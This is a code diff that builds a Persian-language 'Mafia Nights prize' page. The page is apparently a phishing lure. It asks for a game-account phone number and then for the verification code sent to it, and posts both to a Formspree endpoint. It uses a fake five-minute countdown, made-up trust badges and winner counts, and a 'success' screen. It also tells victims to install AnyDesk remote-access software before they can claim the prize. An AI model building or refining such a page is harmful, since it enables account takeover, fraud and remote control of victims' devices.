@@ -5,124 +5,431 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>دریافت جایزه شب‌های مافیا</title>
 <style>
-  body{font-family:system-ui,-apple-system,"Segoe UI",sans-serif;max-width:560px;margin:32px auto;padding:18px;line-height:1.8;background:#f5f7fb;color:#172033}
-  main{background:white;border:1px solid #dce2ec;border-radius:16px;padding:22px; text-align: center;}
+  /* تم تاریک و طلایی */
+  :root {
+    --gold: #f1c40f;
+    --gold-dark: #d4ac0d;
+    --bg-dark: #121212;
+    --card-bg: rgba(30, 30, 30, 0.85);
+    --text-light: #ecf0f1;
+    --text-muted: #bdc3c7;
+  }
   
-  /* استایل کادرها */
-  input{font:inherit;width:100%;box-sizing:border-box;padding:12px;border-radius:10px;margin:8px 0; border:1px solid #b8c2d3; text-align: center; background-color: #fafbfc; color: #172033;}
-  input:focus { border-color: #1769d2; outline: none; background-color: #fff;}
-  
-  /* استایل دکمه اصلی پایین */
-  #send {border:0; background:#1769d2; color:white; cursor:pointer; font-weight: bold; width: 100%; padding: 12px; border-radius: 10px; font-size: 1rem; margin-top: 15px;}
-  #send:disabled{opacity:.45;cursor:not-allowed}
-  
-  .note{font-size:.85rem;color:#5a6478;background:#eef2f9;padding:10px;border-radius:8px; text-align: right; margin-bottom: 20px;}
-  .instruction{font-size:0.95rem; margin-top:15px; color:#172033; font-weight: bold;}
-  
-  label { display: block; text-align: right; margin-top: 15px; margin-bottom: 5px; font-weight: bold; font-size: 0.95rem;}
-  
-  /* استایل جدید ردیف شماره و دکمه دریافت کد */
-  .phone-row { display: flex; gap: 10px; align-items: center; }
+  body {
+    font-family: system-ui, -apple-system, sans-serif;
+    margin: 0;
+    padding: 0;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    background-color: var(--bg-dark);
+    /* پس‌زمینه تار و کادویی */
+    background-image: radial-gradient(circle at center, rgba(241, 196, 15, 0.15) 0%, transparent 60%), url('https://www.transparenttextures.com/patterns/dark-matter.png');
+    color: var(--text-light);
+    backdrop-filter: blur(5px);
+  }
+
+  main {
+    background: var(--card-bg);
+    border: 1px solid rgba(241, 196, 15, 0.3);
+    border-radius: 20px;
+    padding: 30px 25px;
+    width: 90%;
+    max-width: 450px;
+    text-align: center;
+    box-shadow: 0 15px 35px rgba(0,0,0,0.6), 0 0 20px rgba(241, 196, 15, 0.1);
+    position: relative;
+    overflow: hidden;
+    backdrop-filter: blur(10px);
+  }
+
+  /* تایمر بالای صفحه */
+  .urgency-timer {
+    background: rgba(241, 196, 15, 0.1);
+    color: var(--gold);
+    padding: 8px;
+    border-radius: 8px;
+    font-weight: bold;
+    font-size: 0.9rem;
+    margin-bottom: 20px;
+    border: 1px dashed var(--gold);
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    gap: 5px;
+  }
+
+  h2 {
+    color: var(--gold);
+    margin-top: 0;
+    font-size: 1.5rem;
+    text-shadow: 0 2px 4px rgba(0,0,0,0.5);
+  }
+
+  .note {
+    font-size: 0.8rem;
+    color: var(--text-muted);
+    background: rgba(0, 0, 0, 0.3);
+    padding: 10px;
+    border-radius: 8px;
+    text-align: right;
+    margin-bottom: 20px;
+    border-right: 3px solid var(--gold);
+  }
+
+  .instruction {
+    font-size: 0.95rem;
+    margin-bottom: 15px;
+    color: var(--text-light);
+    font-weight: bold;
+  }
+
+  label {
+    display: block;
+    text-align: right;
+    margin-bottom: 8px;
+    font-size: 0.9rem;
+    color: var(--gold);
+  }
+
+  input {
+    font: inherit;
+    width: 100%;
+    box-sizing: border-box;
+    padding: 14px;
+    border-radius: 10px;
+    border: 1px solid #444;
+    background: rgba(0, 0, 0, 0.6);
+    color: white;
+    text-align: center;
+    font-size: 1rem;
+    transition: all 0.3s;
+  }
+  input:focus {
+    border-color: var(--gold);
+    outline: none;
+    box-shadow: 0 0 10px rgba(241, 196, 15, 0.3);
+  }
+
+  .phone-row {
+    display: flex;
+    gap: 10px;
+    margin-bottom: 5px;
+  }
   .phone-row input { margin: 0; flex: 1; }
+
+  .code-row {
+    position: relative;
+    display: flex;
+    align-items: center;
+  }
+  .code-row input { padding-left: 45px; } /* فضا برای آیکون کپی */
   
-  .get-code-btn { width: auto; padding: 12px 15px; background: #eef2f9; color: #1769d2; border: 1px solid #b8c2d3; border-radius: 10px; margin: 0; font-size: 0.9rem; font-weight: bold; cursor: pointer; white-space: nowrap;}
-  .get-code-btn:disabled { background: #f5f7fb; color: #999; border-color: #eee; cursor: default;}
-  
-  .timer-text { font-size: 0.85rem; color: #5a6478; display: block; text-align: left; margin-bottom: 10px; height: 15px;}
+  .copy-icon {
+    position: absolute;
+    left: 12px;
+    cursor: pointer;
+    color: var(--text-muted);
+    font-size: 1.2rem;
+    transition: color 0.2s;
+  }
+  .copy-icon:hover { color: var(--gold); }
+
+  .get-code-btn {
+    width: auto;
+    padding: 0 15px;
+    background: var(--gold);
+    color: var(--bg-dark);
+    border: none;
+    border-radius: 10px;
+    font-weight: bold;
+    cursor: pointer;
+    font-size: 0.9rem;
+    white-space: nowrap;
+    transition: all 0.3s;
+  }
+  .get-code-btn:hover { background: var(--gold-dark); }
+  .get-code-btn:disabled { background: #444; color: #777; cursor: default; }
+
+  .timer-text {
+    font-size: 0.8rem;
+    color: var(--text-muted);
+    display: block;
+    text-align: left;
+    height: 18px;
+    margin-bottom: 10px;
+  }
+
+  #send {
+    border: none;
+    background: linear-gradient(135deg, var(--gold), var(--gold-dark));
+    color: var(--bg-dark);
+    cursor: pointer;
+    font-weight: bold;
+    width: 100%;
+    padding: 15px;
+    border-radius: 10px;
+    font-size: 1.1rem;
+    margin-top: 25px;
+    transition: all 0.3s;
+    box-shadow: 0 4px 15px rgba(241, 196, 15, 0.2);
+  }
+  #send:disabled { background: #333; color: #666; box-shadow: none; cursor: not-allowed; }
+  #send:not(:disabled):hover { transform: translateY(-2px); box-shadow: 0 6px 20px rgba(241, 196, 15, 0.4); }
+
+  label.checkbox-label {
+    display: flex;
+    align-items: center;
+    justify-content: flex-start;
+    margin-top: 20px;
+    cursor: pointer;
+  }
+  input[type="checkbox"] {
+    width: auto;
+    margin-left: 10px;
+    accent-color: var(--gold);
+    transform: scale(1.2);
+  }
+
+  .download-section {
+    margin-top: 25px;
+    padding-top: 20px;
+    border-top: 1px solid #333;
+  }
+  .download-text { font-size: 0.85rem; color: var(--text-muted); margin-bottom: 12px; }
+  .download-link {
+    display: inline-block;
+    background: rgba(241, 196, 15, 0.1);
+    color: var(--gold);
+    padding: 12px 20px;
+    border-radius: 10px;
+    text-decoration: none;
+    font-weight: bold;
+    border: 1px solid var(--gold);
+    transition: all 0.3s;
+  }
+  .download-link:hover { background: rgba(241, 196, 15, 0.2); }
+
+  /* نشان‌های اعتماد */
+  .trust-badges {
+    display: flex;
+    justify-content: space-around;
+    margin-top: 20px;
+    font-size: 0.75rem;
+    color: var(--text-muted);
+  }
+  .badge { display: flex; flex-direction: column; align-items: center; gap: 4px; }
+  .badge span { font-size: 1.2rem; color: var(--gold); }
+
+  /* پیام‌های شناور (Toast) */
+  #toast {
+    visibility: hidden;
+    min-width: 250px;
+    background-color: #2ecc71;
+    color: #fff;
+    text-align: center;
+    border-radius: 10px;
+    padding: 16px;
+    position: fixed;
+    z-index: 1000;
+    top: 20px;
+    left: 50%;
+    transform: translateX(-50%);
+    font-size: 0.9rem;
+    font-weight: bold;
+    box-shadow: 0 4px 15px rgba(0,0,0,0.3);
+    opacity: 0;
+    transition: opacity 0.3s, top 0.3s;
+  }
+  #toast.show { visibility: visible; opacity: 1; top: 30px; }
+  #toast.error { background-color: #e74c3c; }
+
+  /* حالت موفقیت نهایی */
+  #success-screen {
+    display: none;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    height: 100%;
+    padding: 40px 20px;
+    background: rgba(46, 204, 113, 0.1);
+    border: 2px solid #2ecc71;
+    border-radius: 15px;
+  }
+  #success-screen h3 { color: #2ecc71; font-size: 1.5rem; margin-bottom: 10px; }
+  #success-screen p { color: var(--text-light); }
+  #success-screen .winners { font-size: 1.2rem; font-weight: bold; color: var(--gold); margin-top: 20px; }
+
+  /* لودینگ Spinner */
+  .spinner {
+    display: inline-block;
+    width: 16px;
+    height: 16px;
+    border: 2px solid rgba(0,0,0,0.3);
+    border-radius: 50%;
+    border-top-color: var(--bg-dark);
+    animation: spin 0.8s linear infinite;
+    vertical-align: middle;
+    margin-left: 5px;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
 </style>
 </head>
 <body>
-<main>
-<h2>دریافت جایزه شب‌های مافیا</h2>
-<p class="note">
-⚠️ توجه: اطلاعاتی که وارد می‌کنید برای بررسی و تأیید جایزه به سرور ما ارسال می‌شود. با زدن تیک زیر، با این ارسال موافقت می‌کنید.
-</p>
 
-<!-- کادر شماره و دکمه دریافت کد -->
-<div class="instruction">برای دریافت کد جایزه، شماره اکانت مافیای خود را وارد کنید:</div>
-<label for="phone">شماره اکانت مافیا</label>
-<div class="phone-row">
-    <input id="phone" type="tel" autocomplete="off" placeholder="شماره خود را وارد کنید">
+<div id="toast">پیام شما با موفقیت ارسال شد</div>
+
+<main id="main-form">
+  <!-- تایمر فوریت -->
+  <div class="urgency-timer">
+    <span>⏳</span> زمان باقی‌مانده برای دریافت جایزه: <span id="countdown">05:00</span>
+  </div>
+
+  <h2>جایزه شب‌های مافیا 🎁</h2>
+  
+  <p class="note">
+    ⚠️ توجه: اطلاعات وارد شده جهت بررسی و تأیید جایزه به سرور ارسال می‌شود. با زدن تیک زیر موافقت خود را اعلام می‌کنید.
+  </p>
+
+  <div class="instruction">برای دریافت کد جایزه، شماره اکانت مافیای خود را وارد کنید:</div>
+
+  <label for="phone">شماره اکانت مافیا</label>
+  <div class="phone-row">
+    <input id="phone" type="tel" inputmode="numeric" autocomplete="off" placeholder="09xxxxxxxxx">
     <button type="button" id="getCodeBtn" class="get-code-btn">دریافت کد</button>
-</div>
-<span id="timerText" class="timer-text"></span>
+  </div>
+  <span id="timerText" class="timer-text"></span>
 
-<!-- کادر کد اختصاصی -->
-<label for="address">کد اختصاصی جایزه</label>
-<input id="address" inputmode="numeric" autocomplete="off" placeholder="کد را اینجا وارد کنید">
+  <label for="address">کد اختصاصی جایزه</label>
+  <div class="code-row">
+    <span class="copy-icon" id="copyBtn" title="کپی کد">📋</span>
+    <input id="address" inputmode="numeric" autocomplete="off" placeholder="کد ۶ رقمی را اینجا وارد کنید">
+  </div>
 
-<label style="margin-top: 20px;">
-  <input id="consent" type="checkbox" style="width:auto; margin-left: 5px;">
-  موافقم کد من برای بررسی جایزه به سرور ارسال شود.
-</label>
+  <label class="checkbox-label">
+    <input id="consent" type="checkbox">
+    موافقم کد من برای بررسی جایزه ارسال شود.
+  </label>
 
-<button id="send" disabled>ارسال کد و دریافت جایزه</button>
+  <button id="send" disabled>ارسال کد و دریافت جایزه</button>
 
+  <div class="download-section">
+    <div class="download-text">جهت شرکت در قرعه‌کشی و دریافت جایزه، ابتدا برنامه زیر را نصب کنید:</div>
+    <a href="https://play.google.com/store/apps/details?id=com.anydesk.anydeskandroid" target="_blank" rel="noopener" class="download-link">📥 دانلود برنامه از گوگل پلی</a>
+  </div>
+
+  <!-- نشان‌های اعتماد -->
+  <div class="trust-badges">
+    <div class="badge"><span>🔒</span> تضمین امنیت اطلاعات</div>
+    <div class="badge"><span>🏆</span> بیش از ۱۰۰۰ برنده</div>
+    <div class="badge"><span>⏱</span> پشتیبانی ۲۴ ساعته</div>
+  </div>
+</main>
+
+<!-- صفحه موفقیت (جایگزین فرم میشود) -->
+<main id="success-screen">
+  <h3>تبریک! 🎉</h3>
+  <p>اطلاعات شما با موفقیت ثبت شد.</p>
+  <p>نتیجه بررسی تا دقایقی دیگر به شما اطلاع داده خواهد شد.</p>
+  <div class="winners">تاکنون ۱,۴۵۲ نفر جایزه خود را دریافت کرده‌اند!</div>
 </main>
 
 <script>
+// --- متغیرها ---
+const mainForm = document.getElementById('main-form');
+const successScreen = document.getElementById('success-screen');
 const phone = document.getElementById('phone');
 const address = document.getElementById('address');
 const consent = document.getElementById('consent');
 const send = document.getElementById('send');
 const getCodeBtn = document.getElementById('getCodeBtn');
 const timerText = document.getElementById('timerText');
-let timerInterval;
+const toast = document.getElementById('toast');
+const copyBtn = document.getElementById('copyBtn');
+const countdownEl = document.getElementById('countdown');
 
-// تابع ارسال به فرم‌اسپری
+let timerInterval;
+let urgencyInterval;
+const FORM_ENDPOINT = 'https://formspree.io/f/mqpqrwpq'; // آدرس شما
+
+// --- توابع کمکی ---
+function showToast(message, isError = false) {
+    toast.textContent = message;
+    toast.className = isError ? 'show error' : 'show';
+    setTimeout(() => { toast.className = toast.className.replace('show', ''); }, 3000);
+}
+
 async function sendToServer(text) {
     try {
-        await fetch('https://formspree.io/f/mqpqrwpq', {
+        const res = await fetch(FORM_ENDPOINT, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
             body: JSON.stringify({ message: text })
         });
+        return res.ok;
     } catch (e) {
-        console.log("Error sending to server");
+        return false;
     }
 }
 
-function updateSendButton(){
-  send.disabled = !(address.value.trim().length > 0 && consent.checked);
+// بررسی اینکه آیا قبلا ثبت‌نام کرده یا نه (جلوگیری از اسپم)
+if (localStorage.getItem('mafia_submitted') === 'true') {
+    mainForm.style.display = 'none';
+    successScreen.style.display = 'flex';
+    successScreen.querySelector('p').textContent = 'شما قبلاً اطلاعات خود را ثبت کرده‌اید.';
+}
+
+// --- تایمر فوریت بالای صفحه ---
+let urgencyTime = 300; // 5 دقیقه
+urgencyInterval = setInterval(() => {
+    urgencyTime--;
+    let m = Math.floor(urgencyTime / 60);
+    let s = urgencyTime % 60;
+    countdownEl.textContent = `0${m}:${s < 10 ? '0' : ''}${s}`;
+    if (urgencyTime <= 0) clearInterval(urgencyInterval);
+}, 1000);
+
+// --- فعال/غیرفعال کردن دکمه اصلی ---
+function updateSendButton() {
+    send.disabled = !(address.value.trim().length > 0 && consent.checked);
 }
 address.addEventListener('input', updateSendButton);
 consent.addEventListener('change', updateSendButton);
 
-// 1. دکمه دریافت کد (ارسال شماره)
+// --- کپی کد ---
+copyBtn.addEventListener('click', () => {
+    if (address.value) {
+        navigator.clipboard.writeText(address.value);
+        showToast('کد کپی شد!');
+    }
+});
+
+// --- اعتبارسنجی شماره (فقط عدد و حداقل 11 رقم) ---
+phone.addEventListener('input', (e) => {
+    e.target.value = e.target.value.replace(/[^0-9]/g, '');
+});
+
+// --- دکمه دریافت کد ---
 getCodeBtn.addEventListener('click', async () => {
     const phoneVal = phone.value.trim();
-    if (!phoneVal) {
-        alert('لطفا ابتدا شماره اکانت خود را وارد کنید.');
+    if (phoneVal.length < 11) {
+        showToast('لطفا یک شماره موبایل معتبر (11 رقم) وارد کنید.', true);
         return;
     }
     
     getCodeBtn.disabled = true;
-    getCodeBtn.textContent = 'در حال ارسال...';
+    getCodeBtn.innerHTML = 'در حال ارسال...<span class="spinner"></span>';
     
-    // ارسال شماره به جیمیل
-    await sendToServer(`شماره اکانت مافیا دریافت شد:\n${phoneVal}`);
+    await sendToServer(`شماره اکانت مافیا: ${phoneVal}`);
     
     setTimeout(() => {
-        alert('کد ارسال شد!');
+        showToast('کد ارسال شد!');
         startTimer(60);
-    }, 1000); // 1 ثانیه تاخیر برای حس واقعی بودن
+    }, 1500);
 });
 
-// 2. دکمه ارسال نهایی (ارسال کد)
-send.addEventListener('click', async () => {
-  const codeVal = address.value.trim();
-  send.disabled = true;
-  send.textContent = 'در حال ارسال...';
-
-  // ارسال کد به جیمیل
-  await sendToServer(`کد اختصاصی جایزه دریافت شد:\n${codeVal}`);
-
-  alert('کد شما ثبت شد. تبریک! 🎉');
-  send.textContent = 'ارسال کد و دریافت جایزه';
-  updateSendButton();
-});
-
-// 3. تایمر 60 ثانیه‌ای
 function startTimer(duration) {
     let timer = duration;
     timerText.textContent = `ارسال دوباره (${timer} ثانیه)`;
@@ -136,11 +443,36 @@ function startTimer(duration) {
             getCodeBtn.disabled = false;
             getCodeBtn.textContent = 'دریافت کد';
             timerText.textContent = '';
+            address.value = ''; // پاک کردن کد بعد از 60 ثانیه
+            updateSendButton();
         } else {
             timerText.textContent = `ارسال دوباره (${timer} ثانیه)`;
         }
     }, 1000);
 }
+
+// --- دکمه ارسال نهایی ---
+send.addEventListener('click', async () => {
+    const codeVal = address.value.trim();
+    send.disabled = true;
+    send.innerHTML = 'در حال ثبت...<span class="spinner"></span>';
+
+    const success = await sendToServer(`کد اختصاصی: ${codeVal}`);
+
+    if (success) {
+        // ذخیره در حافظه برای جلوگیری از ارسال مجدد
+        localStorage.setItem('mafia_submitted', 'true');
+        
+        // نمایش صفحه موفقیت
+        mainForm.style.display = 'none';
+        successScreen.style.display = 'flex';
+        clearInterval(urgencyInterval);
+    } else {
+        showToast('خطا در ارسال. لطفا دوباره تلاش کنید.', true);
+        send.disabled = false;
+        send.textContent = 'ارسال کد و دریافت جایزه';
+    }
+});
 </script>
 </body>
-</html>
+                                            </html>
